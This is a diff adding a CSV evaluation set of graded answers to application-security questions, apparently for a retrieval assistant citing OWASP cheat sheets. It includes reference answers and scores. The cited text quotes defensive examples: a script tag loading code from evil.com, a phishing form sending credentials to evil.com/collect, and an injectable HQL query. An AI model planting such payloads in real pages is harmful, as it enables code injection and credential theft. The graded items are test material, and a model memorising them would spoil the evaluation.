@@ -1,0 +1,759 @@
+﻿grade_id,question,reference_answer,grading_notes,answer,correctness,cited_text,evidence_support
+1,When should I use scrypt?,When Argon2id isn't available.,,"Use scrypt when you need to store passwords securely, as it is designed to be computationally expensive and slow, making it resistant to brute-force attacks.",0,(no valid citation),n
+2,When should I use scrypt?,When Argon2id isn't available.,,"When Argon2id is not available, scrypt should be used for password hashing. [Password_Storage#scrypt]",2,"Password Storage > scrypt
+
+[scrypt](http://www.tarsnap.com/scrypt/scrypt.pdf) is a password-based key derivation function created by [Colin Percival](https://twitter.com/cperciva). While [Argon2id](#argon2id) should be the best choice for password hashing, [scrypt](#scrypt) should be used when the former is not available.
+
+Like [Argon2id](#argon2id), scrypt has three parameters that can be configured: the minimum memory cost parameter (N), the blocksize (r), and the degree of parallelism (p). Use one of the following settings:
+
+- N=2^17 (128 MiB), r=8 (1024 bytes), p=1
+- N=2^16 (64 MiB), r=8 (1024 bytes), p=2
+- N=2^15 (32 MiB), r=8 (1024 bytes), p=3
+- N=2^14 (16 MiB), r=8 (1024 bytes), p=5
+- N=2^13 (8 MiB), r=8 (1024 bytes), p=10
+
+These configuration settings provide a similar minimal level of defense, with the main trade-off between parallelism and RAM usage.",y
+3,When should I use scrypt?,When Argon2id isn't available.,,"When Argon2id is not available, use scrypt [Password_Storage#introduction-1]",2,"Password Storage > Introduction
+
+This cheat sheet advises you on the proper methods for storing passwords for authentication. When passwords are stored, they must be protected from an attacker even if the application or database is compromised. Fortunately, a majority of modern languages and frameworks provide built-in functionality to help store passwords safely. Passwords should never be stored in plain text. Instead, they must be protected using strong, slow hashing algorithms such as Argon2id, bcrypt, or PBKDF2. A unique salt must be added to each password to prevent attackers from using precomputed lookup tables like rainbow tables. Fast hashing algorithms such as SHA‑256 are not suitable for password storage because they allow attackers to perform large numbers of guesses quickly. Using slow, memory‑hard algorithms makes brute‑force attacks significantly more difficult, expensive, and time‑consuming. To sum up our recommendations: - **Use [Argon2id](#argon2id) with a minimum configuration of 19 MiB of memory, an iteration count of 2, and 1 degree of parallelism.** - **If [Argon2id](#argon2id) is not available, use [scrypt](#scrypt) with a minimum CPU/memory cost parameter of (2^17), a minimum block size of 8 (1024 bytes), and a parallelization parameter of 1.** - **For legacy systems using [bcrypt](#bcrypt), use a work factor of 10 or more and with a password limit of 72 bytes.** - **If FIPS-140 compliance is required, use [PBKDF2](#pbkdf2) with a work factor of 600,000 or more and set with an internal hash function of HMAC-SHA-256.** - **Consider using a [pepper](#peppering) to provide additional defense in depth (though alone, it provides no additional",y
+4,How do you implement proper prevention of SQL injection on your apps?,Implement parameterized queries on the SQL code of your application by using `?` as placeholders for the values.,,"To prevent SQL injection, follow these best practices:
+
+1. **Use Prepared Statements**: Separate SQL code from user input using prepared statements. This ensures that user input is treated as literal input, not as part of the SQL code.
+2. **Parameterized Queries**: Use parameterized queries, which allow you to pass user input as parameters to the SQL query, rather than concatenating it into the query string.
+3. **Input Validation**: Validate user input to ensure it conforms to expected formats and patterns.
+4. **Least Privilege**: Grant database users the least privileges necessary to perform their tasks, reducing the attack surface.
+5. **Regularly Update and Patch**: Regularly update and patch your database management system, frameworks, and libraries to ensure you have the latest security patches.
+
+By implementing these measures, you can significantly reduce the risk of SQL injection attacks on your applications.",2,(no valid citation),n
+5,How do you implement proper prevention of SQL injection on your apps?,Implement parameterized queries on the SQL code of your application by using `?` as placeholders for the values.,,"To implement proper prevention of SQL injection on your apps, follow these steps:
+
+1. Define the SQL structure separately from its data values [SQL_Injection_Prevention#introduction].
+2. Bind those values through the database API using parameterized queries for dynamic data values [SQL_Injection_Prevention#introduction].
+3. Use fixed application-owned choices for dynamic table names, column names, sort order (`ASC`, `DESC`), etc. [SQL_Injection_Prevention#introduction].
+4. Minimize the privileges assigned to every database account in your environment [SQL_Injection_Prevention#least-privilege-1].
+5. Use parameterized queries when including dynamic data in SQL requests [SQL_Injection_Prevention#primary-defenses].
+6. For structural parts that cannot be parameterized, map user choices to a strict allow-list of fixed, application-owned values [SQL_Injection_Prevention#primary-defenses].
+7. Relying on manually escaping dynamic inputs is error-prone and is strongly discouraged [SQL_Injection_Prevention#primary-defenses].
+8. Use a designated database user account for each separate web application that requires access to the database [SQL_Injection_Prevention#least-privilege-3].
+9. Use SQL views to further increase the granularity of access by limiting the read access to specific fields of a table or joins of tables [SQL_Injection_Prevention#least-privilege-3].
+10. Verify your database's view privilege rules [SQL_Injection_Prevention#least-privilege-3].
+
+By following these steps, you can effectively prevent SQL injection attacks on your applications.",2,"SQL Injection Prevention > Introduction
+
+A SQL injection attack occurs when untrusted data (usually strings) becomes part of a query's SQL syntax, modifying the logic of the SQL request.
+
+The malicious data can come from various sources such as:
+
+- an HTTP request (for example, from a malicious user);
+- an LDAP directory;
+- an incoming email;
+- a third party REST API service;
+- the database itself.
+
+**Impact:** A successful SQL injection attack can, depending on database features and privileges, read data from the database, modify database data (insert/update/delete), execute administration operations on the database (such as shutdown the DBMS), recover the content of a given file existing on the DBMS file system or write files into the file system, and, in some cases, execute operating system commands.
+
+**Resolution:** define the SQL structure separately from its data values, then bind those values through the database API:
+
+- use parameterized queries for dynamic data values;
+- use fixed application-owned choices for dynamic table names, column names, sort order (`ASC`, `DESC`), etc.
+
+These controls apply regardless of whether data comes from an HTTP request, another service, or previously stored data.
+
+A related class of vulnerability affects object-relational mapping (ORM) frameworks, such as JPA/Hibernate, which have their own query language (JPQL/HQL). Applications using these frameworks might be vulnerable to injections of these query languages:
+
+- JPQL injections (JPA);
+- HQL injections (Hibernate).
+
+For other injection types, see the [Injection Prevention Cheat Sheet](Injection_Prevention_Cheat_Sheet.md).
+
+-----
+
+SQL Injection Prevention > Least Privilege
+
+We also recommend adopting all of these additional defenses to provide defense in depth to limit damage in case of successful SQL injection attacks. To minimize the potential damage of a successful SQL injection attack, you should minimize the privileges assigned to every database account in your environment. Start from the ground up to determine what access rights your application accounts require, rather than trying to figure out what access rights you need to take away. Make sure that accounts that only need read access are only granted read access to the tables they need access to. DO NOT ASSIGN DBA OR ADMIN TYPE ACCESS TO YOUR APPLICATION ACCOUNTS. We understand that this is easy, and everything just ""works"" when you do it this way, but it is very dangerous. #### Minimizing Application and OS Privileges SQL injection is not the only threat to your database data. Attackers can simply change the parameter values from one of the legal values they are presented with, to a value that is unauthorized for them, but the application itself might be authorized to access. As such, minimizing the privileges granted to your application will reduce the likelihood of such unauthorized access attempts, even when an attacker is not trying to use SQL injection as part of their exploit. While you are at it, you should minimize the privileges of the operating system account that the DBMS runs under. Don't run your DBMS as root or system! Most DBMSs run out of the box
+
+-----
+
+SQL Injection Prevention > Primary Defenses
+
+The preferred patterns are:
+
+- **parameterized queries** when including dynamic data in SQL requests;
+- for structural parts that cannot be parameterized (table names, column names, sort direction), map user choices to a **strict allow-list** of fixed, application-owned values.
+
+Relying on manually escaping dynamic inputs is error-prone and is strongly discouraged.
+
+-----
+
+SQL Injection Prevention > Least Privilege
+
+In general, each separate web application that requires access to the database should have a designated database user account that the application will use to connect to the DB. That way, the designer of the application can have good granularity in the access control, thus reducing the privileges as much as possible. Each DB user will then have select access to only what it needs, and write-access as needed. As an example, a login page requires read access to the username and password fields of a table, but no write access of any form (no insert, update, or delete). However, the sign-up page certainly requires insert privilege to that table; this restriction can only be enforced if these web apps use different DB users to connect to the database. #### Enhancing Least Privilege with SQL Views You can use SQL views to further increase the granularity of access by limiting the read access to specific fields of a table or joins of tables. It could have additional benefits. For example, a product catalog can use a view that exposes product names and retail prices while omitting supplier costs. Grant the application's database account only `SELECT` access to that view, without access to the underlying table or other objects that expose the omitted fields. Verify your database's view privilege rules; for example, [PostgreSQL normally checks underlying table access using the view owner's privileges](https://www.postgresql.org/docs/current/sql-createview.html). This limits the data exposed through a compromised application account. Queries against views still require parameterization to prevent",y
+6,How do you implement proper prevention of SQL injection on your apps?,Implement parameterized queries on the SQL code of your application by using `?` as placeholders for the values.,,"To implement proper prevention of SQL injection on your apps, you should:
+
+1. Define the SQL structure separately from its data values, then bind those values through the database API [SQL_Injection_Prevention#introduction].
+2. Use parameterized queries for dynamic data values [SQL_Injection_Prevention#primary-defenses].
+3. Use fixed application-owned choices for dynamic table names, column names, sort order (`ASC`, `DESC`), etc. [SQL_Injection_Prevention#primary-defenses].
+4. Minimize the privileges assigned to every database account in your environment [SQL_Injection_Prevention#least-privilege-1].
+5. Use a strict allow-list of fixed, application-owned values for structural parts that cannot be parameterized [SQL_Injection_Prevention#primary-defenses].
+6. Rely on parameterized queries and strict allow-lists, rather than manually escaping dynamic inputs [SQL_Injection_Prevention#primary-defenses].
+
+Additionally, for ORM frameworks such as Hibernate, use parameterized queries and named parameters to prevent HQL injection [SQL_Injection_Prevention#sql-injection-in-orm-query-languages].",2,"SQL Injection Prevention > Introduction
+
+A SQL injection attack occurs when untrusted data (usually strings) becomes part of a query's SQL syntax, modifying the logic of the SQL request.
+
+The malicious data can come from various sources such as:
+
+- an HTTP request (for example, from a malicious user);
+- an LDAP directory;
+- an incoming email;
+- a third party REST API service;
+- the database itself.
+
+**Impact:** A successful SQL injection attack can, depending on database features and privileges, read data from the database, modify database data (insert/update/delete), execute administration operations on the database (such as shutdown the DBMS), recover the content of a given file existing on the DBMS file system or write files into the file system, and, in some cases, execute operating system commands.
+
+**Resolution:** define the SQL structure separately from its data values, then bind those values through the database API:
+
+- use parameterized queries for dynamic data values;
+- use fixed application-owned choices for dynamic table names, column names, sort order (`ASC`, `DESC`), etc.
+
+These controls apply regardless of whether data comes from an HTTP request, another service, or previously stored data.
+
+A related class of vulnerability affects object-relational mapping (ORM) frameworks, such as JPA/Hibernate, which have their own query language (JPQL/HQL). Applications using these frameworks might be vulnerable to injections of these query languages:
+
+- JPQL injections (JPA);
+- HQL injections (Hibernate).
+
+For other injection types, see the [Injection Prevention Cheat Sheet](Injection_Prevention_Cheat_Sheet.md).
+
+-----
+
+SQL Injection Prevention > Primary Defenses
+
+The preferred patterns are:
+
+- **parameterized queries** when including dynamic data in SQL requests;
+- for structural parts that cannot be parameterized (table names, column names, sort direction), map user choices to a **strict allow-list** of fixed, application-owned values.
+
+Relying on manually escaping dynamic inputs is error-prone and is strongly discouraged.
+
+-----
+
+SQL Injection Prevention > Least Privilege
+
+We also recommend adopting all of these additional defenses to provide defense in depth to limit damage in case of successful SQL injection attacks. To minimize the potential damage of a successful SQL injection attack, you should minimize the privileges assigned to every database account in your environment. Start from the ground up to determine what access rights your application accounts require, rather than trying to figure out what access rights you need to take away. Make sure that accounts that only need read access are only granted read access to the tables they need access to. DO NOT ASSIGN DBA OR ADMIN TYPE ACCESS TO YOUR APPLICATION ACCOUNTS. We understand that this is easy, and everything just ""works"" when you do it this way, but it is very dangerous. #### Minimizing Application and OS Privileges SQL injection is not the only threat to your database data. Attackers can simply change the parameter values from one of the legal values they are presented with, to a value that is unauthorized for them, but the application itself might be authorized to access. As such, minimizing the privileges granted to your application will reduce the likelihood of such unauthorized access attempts, even when an attacker is not trying to use SQL injection as part of their exploit. While you are at it, you should minimize the privileges of the operating system account that the DBMS runs under. Don't run your DBMS as root or system! Most DBMSs run out of the box
+
+-----
+
+SQL Injection Prevention > SQL Injection in ORM Query Languages
+
+Some ORM frameworks such as [Hibernate](https://hibernate.org/) use dedicated query languages, such as Hibernate Query Language (HQL), which may suffer from the same injection problems ([HQL Injection](https://cwe.mitre.org/data/definitions/564.html)):
+
+```java
+// UNSAFE: HQL injection!
+Query unsafeHQLQuery = session.createQuery(""from Inventory where productID='""+userSuppliedParameter+""'"");
+```
+
+Parameterized queries are the recommended solution here as well:
+
+```java
+// Here is a safe version of the same query using named parameters
+Query safeHQLQuery = session.createQuery(""from Inventory where productID=:productid"");
+safeHQLQuery.setParameter(""productid"", userSuppliedParameter);
+```",y
+7,"How do you implement the ""Least Privilege"" principle for your app's database access?","By giving your app only the database access it needs, and never admin access. If an attacker gets in through the app, they will only be able to do what the app is allowed to do.",,"To implement the ""Least Privilege"" principle for your app's database access, follow these steps:
+
+1. Determine what access rights your application accounts require, rather than trying to figure out what access rights you need to take away. [SQL_Injection_Prevention#least-privilege-1]
+2. Minimize the privileges assigned to every database account in your environment. [SQL_Injection_Prevention#least-privilege-1]
+3. Grant only the necessary privileges to each database account, such as read access to only what it needs, and write-access as needed. [SQL_Injection_Prevention#least-privilege-3]
+4. Use different DB users to connect to the database for each separate web application that requires access. [SQL_Injection_Prevention#least-privilege-3]
+5. Consider creating views that limit access to specific fields of a table or joins of tables. [SQL_Injection_Prevention#least-privilege-3]
+6. Verify your database's view privilege rules to ensure that the access is properly restricted. [SQL_Injection_Prevention#least-privilege-3]
+7. Periodically review permissions in the system for ""privilege creep"" and ensure that the privileges of users in the current environment do not exceed those defined during the design phase. [Authorization#enforce-least-privileges-2]
+
+By following these steps, you can implement the ""Least Privilege"" principle for your app's database access and reduce the risk of unauthorized access to sensitive data or systems.",2,"SQL Injection Prevention > Least Privilege
+
+We also recommend adopting all of these additional defenses to provide defense in depth to limit damage in case of successful SQL injection attacks. To minimize the potential damage of a successful SQL injection attack, you should minimize the privileges assigned to every database account in your environment. Start from the ground up to determine what access rights your application accounts require, rather than trying to figure out what access rights you need to take away. Make sure that accounts that only need read access are only granted read access to the tables they need access to. DO NOT ASSIGN DBA OR ADMIN TYPE ACCESS TO YOUR APPLICATION ACCOUNTS. We understand that this is easy, and everything just ""works"" when you do it this way, but it is very dangerous. #### Minimizing Application and OS Privileges SQL injection is not the only threat to your database data. Attackers can simply change the parameter values from one of the legal values they are presented with, to a value that is unauthorized for them, but the application itself might be authorized to access. As such, minimizing the privileges granted to your application will reduce the likelihood of such unauthorized access attempts, even when an attacker is not trying to use SQL injection as part of their exploit. While you are at it, you should minimize the privileges of the operating system account that the DBMS runs under. Don't run your DBMS as root or system! Most DBMSs run out of the box
+
+-----
+
+SQL Injection Prevention > Least Privilege
+
+In general, each separate web application that requires access to the database should have a designated database user account that the application will use to connect to the DB. That way, the designer of the application can have good granularity in the access control, thus reducing the privileges as much as possible. Each DB user will then have select access to only what it needs, and write-access as needed. As an example, a login page requires read access to the username and password fields of a table, but no write access of any form (no insert, update, or delete). However, the sign-up page certainly requires insert privilege to that table; this restriction can only be enforced if these web apps use different DB users to connect to the database. #### Enhancing Least Privilege with SQL Views You can use SQL views to further increase the granularity of access by limiting the read access to specific fields of a table or joins of tables. It could have additional benefits. For example, a product catalog can use a view that exposes product names and retail prices while omitting supplier costs. Grant the application's database account only `SELECT` access to that view, without access to the underlying table or other objects that expose the omitted fields. Verify your database's view privilege rules; for example, [PostgreSQL normally checks underlying table access using the view owner's privileges](https://www.postgresql.org/docs/current/sql-createview.html). This limits the data exposed through a compromised application account. Queries against views still require parameterization to prevent
+
+-----
+
+Authorization > Enforce Least Privileges
+
+resource, determine what operations, if any, the user (based on role and/or other attributes) must be able to perform on that resource. For an ABAC system ensure all categories of attributes are considered. For example, a Sales Representative may need to access a customer database from the internal network during working hours, but not from home at midnight. - Create tests that validate that the permissions mapped out in the design phase are being correctly enforced. - After the app has been deployed, periodically review permissions in the system for ""privilege creep""; that is, ensure the privileges of users in the current environment do not exceed those defined during the design phase (plus or minus any formally approved changes). - Remember, it is easier to grant users additional permissions rather than to take away some they previously enjoyed. Careful planning and implementation of Least Privileges early in the SDLC can help reduce the risk of needing to revoke permissions that are later deemed overly broad.",y
+8,"How do you implement the ""Least Privilege"" principle for your app's database access?","By giving your app only the database access it needs, and never admin access. If an attacker gets in through the app, they will only be able to do what the app is allowed to do.",,"To implement the ""Least Privilege"" principle for your app's database access, follow these steps:
+
+1. Determine what access rights your application accounts require, rather than trying to figure out what access rights you need to take away. [SQL_Injection_Prevention#least-privilege-1]
+2. Start by granting only the minimum privileges necessary for your application accounts to function. [SQL_Injection_Prevention#least-privilege-1]
+3. Ensure that accounts that only need read access are only granted read access to the tables they need access to. [SQL_Injection_Prevention#least-privilege-1]
+4. Avoid assigning DBA or Admin type access to your application accounts. [SQL_Injection_Prevention#least-privilege-1]
+5. Use different DB users for different web applications, and grant each user only the necessary privileges. [SQL_Injection_Prevention#least-privilege-2]
+6. Use SQL views to further increase the granularity of access by limiting the read access to specific fields of a table or joins of tables. [SQL_Injection_Prevention#least-privilege-3]
+7. Verify your database's view privilege rules to ensure that the view owner's privileges are being checked. [SQL_Injection_Prevention#least-privilege-3]
+8. Periodically review permissions in the system for ""privilege creep"" and ensure that the privileges of users in the current environment do not exceed those defined during the design phase. [Authorization#enforce-least-privileges-2]
+9. Create tests that validate that the permissions mapped out in the design phase are being correctly enforced. [Authorization#enforce-least-privileges-2]
+
+By following these steps, you can implement the ""Least Privilege"" principle for your app's database access and reduce the risk of unauthorized access attempts.",2,"SQL Injection Prevention > Least Privilege
+
+We also recommend adopting all of these additional defenses to provide defense in depth to limit damage in case of successful SQL injection attacks. To minimize the potential damage of a successful SQL injection attack, you should minimize the privileges assigned to every database account in your environment. Start from the ground up to determine what access rights your application accounts require, rather than trying to figure out what access rights you need to take away. Make sure that accounts that only need read access are only granted read access to the tables they need access to. DO NOT ASSIGN DBA OR ADMIN TYPE ACCESS TO YOUR APPLICATION ACCOUNTS. We understand that this is easy, and everything just ""works"" when you do it this way, but it is very dangerous. #### Minimizing Application and OS Privileges SQL injection is not the only threat to your database data. Attackers can simply change the parameter values from one of the legal values they are presented with, to a value that is unauthorized for them, but the application itself might be authorized to access. As such, minimizing the privileges granted to your application will reduce the likelihood of such unauthorized access attempts, even when an attacker is not trying to use SQL injection as part of their exploit. While you are at it, you should minimize the privileges of the operating system account that the DBMS runs under. Don't run your DBMS as root or system! Most DBMSs run out of the box
+
+-----
+
+SQL Injection Prevention > Least Privilege
+
+as part of their exploit. While you are at it, you should minimize the privileges of the operating system account that the DBMS runs under. Don't run your DBMS as root or system! Most DBMSs run out of the box with a very powerful system account. For example, MySQL runs as system on Windows by default! Change the DBMS's OS account to something more appropriate, with restricted privileges. #### Details Of Least Privilege When Developing If an account only needs access to portions of a table, consider creating a view that limits access to that portion of the data and assigning the account access to the view instead of the underlying table. Rarely, if ever, grant create or delete access to database accounts. If you adopt a policy where you use stored procedures everywhere, and don't allow application accounts to directly execute their own queries, then restrict those accounts to only be able to execute the stored procedures they need. Don't grant them any rights directly to the tables in the database. #### Least Admin Privileges For Multiple DBs The designers of web applications should avoid using the same owner/admin account in the web applications to connect to the database. Different DB users should be used for different web applications. In general, each separate web application that requires access to the database should have a designated database user account that the application will use to connect to the DB. That way, the designer of the application can have good granularity
+
+-----
+
+SQL Injection Prevention > Least Privilege
+
+In general, each separate web application that requires access to the database should have a designated database user account that the application will use to connect to the DB. That way, the designer of the application can have good granularity in the access control, thus reducing the privileges as much as possible. Each DB user will then have select access to only what it needs, and write-access as needed. As an example, a login page requires read access to the username and password fields of a table, but no write access of any form (no insert, update, or delete). However, the sign-up page certainly requires insert privilege to that table; this restriction can only be enforced if these web apps use different DB users to connect to the database. #### Enhancing Least Privilege with SQL Views You can use SQL views to further increase the granularity of access by limiting the read access to specific fields of a table or joins of tables. It could have additional benefits. For example, a product catalog can use a view that exposes product names and retail prices while omitting supplier costs. Grant the application's database account only `SELECT` access to that view, without access to the underlying table or other objects that expose the omitted fields. Verify your database's view privilege rules; for example, [PostgreSQL normally checks underlying table access using the view owner's privileges](https://www.postgresql.org/docs/current/sql-createview.html). This limits the data exposed through a compromised application account. Queries against views still require parameterization to prevent
+
+-----
+
+Authorization > Enforce Least Privileges
+
+resource, determine what operations, if any, the user (based on role and/or other attributes) must be able to perform on that resource. For an ABAC system ensure all categories of attributes are considered. For example, a Sales Representative may need to access a customer database from the internal network during working hours, but not from home at midnight. - Create tests that validate that the permissions mapped out in the design phase are being correctly enforced. - After the app has been deployed, periodically review permissions in the system for ""privilege creep""; that is, ensure the privileges of users in the current environment do not exceed those defined during the design phase (plus or minus any formally approved changes). - Remember, it is easier to grant users additional permissions rather than to take away some they previously enjoyed. Careful planning and implementation of Least Privileges early in the SDLC can help reduce the risk of needing to revoke permissions that are later deemed overly broad.",y
+9,"How do you implement the ""Least Privilege"" principle for your app's database access?","By giving your app only the database access it needs, and never admin access. If an attacker gets in through the app, they will only be able to do what the app is allowed to do.",,"To implement the ""Least Privilege"" principle for database access:
+
+1. **Use Role-Based Access Control (RBAC)**: Assign specific roles to users or services, granting only the necessary permissions for their tasks.
+2. **Use Database Views**: Instead of granting direct access to sensitive data, create views that expose only the required data to the application.
+3. **Use Stored Procedures**: Encapsulate database logic within stored procedures, which can be granted specific permissions, limiting the application's access to sensitive data.
+4. **Use Parameterized Queries**: Use parameterized queries to prevent SQL injection attacks and ensure that only authorized data is accessed.
+5. **Monitor and Audit**: Regularly monitor and audit database access to detect and respond to potential security incidents.
+
+By implementing these measures, you can ensure that your application only accesses the database with the least privilege required to perform its tasks, reducing the attack surface and minimizing the risk of data breaches.",1,(no valid citation),n
+10,What is XSS and how do you prevent it?,"XSS happens when an application puts untrusted data (e.g. form input, URL params, data stored by users) into a page in a way that lets the browser treat it as code. To prevent XSS, every place where untrusted data is added to the page needs protection (e.g. prefer safe APIs that treat data as text).",,"**XSS (Cross-Site Scripting)** is a type of web application security vulnerability that allows an attacker to inject malicious JavaScript code into a website, which is then executed by the user's browser.
+
+**Prevention:**
+
+1. **Input Validation**: Validate and sanitize all user input to prevent malicious code from being injected.
+2. **Output Encoding**: Encode user input before displaying it on the page to prevent JavaScript code from being executed.
+3. **Use a Web Application Firewall (WAF)**: A WAF can help detect and prevent XSS attacks.
+4. **Use a Content Security Policy (CSP)**: CSP helps define which sources of content are allowed to be executed on a web page.
+
+By following these best practices, you can significantly reduce the risk of XSS attacks on your web application.",2,(no valid citation),n
+11,What is XSS and how do you prevent it?,"XSS happens when an application puts untrusted data (e.g. form input, URL params, data stored by users) into a page in a way that lets the browser treat it as code. To prevent XSS, every place where untrusted data is added to the page needs protection (e.g. prefer safe APIs that treat data as text).",,"XSS happens when an application puts untrusted data into a page in a way that lets the browser treat it as code [1]. To prevent XSS, every place where untrusted data is added to the page needs protection [1]. Coverage is what matters, not just protecting a certain number of places [1]. 
+
+The appropriate protection depends on how the data is used [1]. Prefer safe APIs that treat data as text [1]. When inserting data into a context that interprets syntax, use the appropriate context-specific output encoding [1]. When an application needs to accept user-authored HTML, use a maintained HTML sanitizer [1]. Input validation can enforce expected formats, but it does not replace these protections [1].
+
+No single technique will solve XSS, using the right combination of defensive techniques will be necessary to prevent XSS [2]. 
+
+[1] [Cross_Site_Scripting_Prevention#xss-defense-philosophy]
+[2] [Cross_Site_Scripting_Prevention#introduction]",2,"Cross Site Scripting Prevention > XSS Defense Philosophy
+
+XSS happens when an application puts untrusted data into a page in a way that lets the browser treat it as code. For example, a user's comment that should appear as plain text instead runs as JavaScript or adds HTML the attacker controls. Untrusted data is anything your application did not create itself, such as form input, URL parameters, data stored by users, and responses from other services.
+
+To prevent XSS, every place where untrusted data is added to the page needs protection. Coverage is what matters: an application that protects 99 places and misses one is still vulnerable. Many frameworks escape every value they render by default, whether it is trusted or not. We recommend this approach, because it does not depend on deciding correctly which data is untrusted.
+
+The appropriate protection depends on how the data is used. Prefer safe APIs that treat data as text. When inserting data into a context that interprets syntax, use the appropriate context-specific output encoding. When an application needs to accept user-authored HTML, use a maintained HTML sanitizer. Input validation can enforce expected formats, but it does not replace these protections. Framework security features help prevent XSS, but unsafe APIs and framework bypasses can reintroduce vulnerabilities.
+
+-----
+
+Cross Site Scripting Prevention > Introduction
+
+This cheat sheet helps developers prevent XSS vulnerabilities.
+
+Cross-Site Scripting (XSS) is a misnomer. Originally this term was derived from early versions of the attack that were primarily focused on stealing data cross-site. Since then, the term has widened to include injection of basically any content. XSS attacks are serious and can lead to account impersonation, observing user behavior, loading external content, stealing sensitive data, and more.
+
+**This cheatsheet contains techniques to prevent or limit the impact of XSS. Since no single technique will solve XSS, using the right combination of defensive techniques will be necessary to prevent XSS.**",y
+12,What is XSS and how do you prevent it?,"XSS happens when an application puts untrusted data (e.g. form input, URL params, data stored by users) into a page in a way that lets the browser treat it as code. To prevent XSS, every place where untrusted data is added to the page needs protection (e.g. prefer safe APIs that treat data as text).",,"XSS stands for Cross-Site Scripting, which is a misnomer that originally referred to stealing data cross-site, but has since widened to include injection of basically any content. XSS attacks are serious and can lead to account impersonation, observing user behavior, loading external content, stealing sensitive data, and more. [Cross_Site_Scripting_Prevention#introduction]
+
+To prevent XSS, every place where untrusted data is added to the page needs protection. Coverage is what matters, not just protecting 99 places and missing one. Many frameworks escape every value they render by default, whether it is trusted or not. We recommend this approach, because it does not depend on deciding correctly which data is untrusted. [Cross_Site_Scripting_Prevention#xss-defense-philosophy]
+
+The appropriate protection depends on how the data is used. Prefer safe APIs that treat data as text. When inserting data into a context that interprets syntax, use the appropriate context-specific output encoding. When an application needs to accept user-authored HTML, use a maintained HTML sanitizer. Input validation can enforce expected formats, but it does not replace these protections. [Cross_Site_Scripting_Prevention#xss-defense-philosophy]
+
+A Content Security Policy (CSP) can defend against XSS attacks in the following ways:
+
+1. Restricting Inline Scripts
+2. Restricting Remote Scripts
+3. Restricting Unsafe JavaScript
+4. Restricting Form submissions
+5. Restricting Objects
+
+Using a CSP that disables the use of inline JavaScript is recommended. [Content_Security_Policy#defense-against-xss]
+
+The HTTP `X-XSS-Protection` response header is a feature of Internet Explorer, Chrome, and Safari that stops pages from loading when they detect reflected cross-site scripting (XSS) attacks. However, it can create XSS vulnerabilities in otherwise safe websites. [HTTP_Headers#x-xss-protection]
+
+Do not set this header or explicitly turn it off. Instead, use a Content Security Policy (CSP) that disables the use of inline JavaScript. [HTTP_Headers#x-xss-protection]",2,"Cross Site Scripting Prevention > Introduction
+
+This cheat sheet helps developers prevent XSS vulnerabilities.
+
+Cross-Site Scripting (XSS) is a misnomer. Originally this term was derived from early versions of the attack that were primarily focused on stealing data cross-site. Since then, the term has widened to include injection of basically any content. XSS attacks are serious and can lead to account impersonation, observing user behavior, loading external content, stealing sensitive data, and more.
+
+**This cheatsheet contains techniques to prevent or limit the impact of XSS. Since no single technique will solve XSS, using the right combination of defensive techniques will be necessary to prevent XSS.**
+
+-----
+
+Cross Site Scripting Prevention > XSS Defense Philosophy
+
+XSS happens when an application puts untrusted data into a page in a way that lets the browser treat it as code. For example, a user's comment that should appear as plain text instead runs as JavaScript or adds HTML the attacker controls. Untrusted data is anything your application did not create itself, such as form input, URL parameters, data stored by users, and responses from other services.
+
+To prevent XSS, every place where untrusted data is added to the page needs protection. Coverage is what matters: an application that protects 99 places and misses one is still vulnerable. Many frameworks escape every value they render by default, whether it is trusted or not. We recommend this approach, because it does not depend on deciding correctly which data is untrusted.
+
+The appropriate protection depends on how the data is used. Prefer safe APIs that treat data as text. When inserting data into a context that interprets syntax, use the appropriate context-specific output encoding. When an application needs to accept user-authored HTML, use a maintained HTML sanitizer. Input validation can enforce expected formats, but it does not replace these protections. Framework security features help prevent XSS, but unsafe APIs and framework bypasses can reintroduce vulnerabilities.
+
+-----
+
+Content Security Policy > Defense against XSS
+
+The increase in XSS (Cross-Site Scripting), clickjacking, and cross-site leak vulnerabilities demands a more __defense in depth__ security approach.
+
+CSP defends against XSS attacks in the following ways:
+
+#### 1. Restricting Inline Scripts
+
+By preventing the page from executing inline scripts, attacks like injecting
+
+```html
+<script>document.body.innerHTML='defaced'</script>
+```
+
+ will not work.
+
+#### 2. Restricting Remote Scripts
+
+By preventing the page from loading scripts from arbitrary servers, attacks like injecting
+
+```html
+<script src=""https://evil.com/hacked.js""></script>
+```
+
+will not work.
+
+#### 3. Restricting Unsafe JavaScript
+
+By preventing the page from executing text-to-JavaScript functions like `eval`, the website will be safe from vulnerabilities like the this:
+
+```js
+// A Simple Calculator
+var op1 = getUrlParameter(""op1"");
+var op2 = getUrlParameter(""op2"");
+var sum = eval(`${op1} + ${op2}`);
+console.log(`The sum is: ${sum}`);
+```
+
+#### 4. Restricting Form submissions
+
+By restricting where HTML forms on your website can submit their data, injecting phishing forms won't work either.
+
+```html
+<form method=""POST"" action=""https://evil.com/collect"">
+<h3>Session expired! Please login again.</h3>
+<label>Username</label>
+<input type=""text"" name=""username""/>
+
+<label>Password</label>
+<input type=""password"" name=""pass""/>
+
+<input type=""Submit"" value=""Login""/>
+</form>
+```
+
+#### 5. Restricting Objects
+
+And by restricting the HTML [object](https://developer.mozilla.org/en-US/docs/Web/HTML/Element/object) tag, it also won't be possible for an attacker to inject malicious flash/Java/other legacy executables on the page.
+
+-----
+
+HTTP Headers > X-XSS-Protection
+
+The HTTP `X-XSS-Protection` response header is a feature of Internet Explorer, Chrome, and Safari that stops pages from loading when they detect reflected cross-site scripting (XSS) attacks.
+
+WARNING: Even though this header can protect users of older web browsers that don't yet support CSP, in some cases, this header can create XSS vulnerabilities in otherwise safe websites [source](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-XSS-Protection).
+
+#### Recommendation
+
+Use a Content Security Policy (CSP) that disables the use of inline JavaScript.
+
+Do not set this header or explicitly turn it off.
+> `X-XSS-Protection: 0`
+
+Please see [Mozilla X-XSS-Protection](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-XSS-Protection) for details.",y
+13,What is threat modeling?,"In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying threats based on this model, and determining responses to these threats.",,"Threat modeling is the process of identifying, analyzing, and prioritizing potential security threats to an application, system, or organization. It involves breaking down the system into its components, identifying potential vulnerabilities, and determining the likelihood and potential impact of each threat.",1,(no valid citation),n
